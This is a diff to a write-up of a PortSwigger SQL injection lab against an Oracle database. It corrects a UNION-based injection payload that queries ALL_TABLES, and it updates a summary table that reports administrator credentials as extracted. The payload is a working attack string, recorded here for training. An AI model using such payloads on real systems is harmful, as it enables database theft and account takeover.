@@ -159,7 +159,7 @@ I queried the Oracle `ALL_TABLES` system view to retrieve table names accessible
 **Payload as recorded during testing:**
 
 ```sql
-' UNION SELECT table_name, NULL FROM all_table--
+' UNION SELECT table_name, NULL FROM all_tables--
 ```
 
 The response revealed the following table name:
@@ -245,8 +245,8 @@ After successfully accessing the administrator account, the PortSwigger lab disp
 | Number of columns | 2 |
 | String-compatible columns | Both columns |
 | Database table | `USERS_TQKNJL` |
-| Username column | `username_tozszs` |
-| Password column | `password_gggrmk` |
+| Username column | `USERNAME_BKWQBN` |
+| Password column | `PASSWORD_AJOFHN` |
 | Administrator credentials | Successfully extracted |
 | Administrator authentication | Successful |
 | Lab status | Completed |
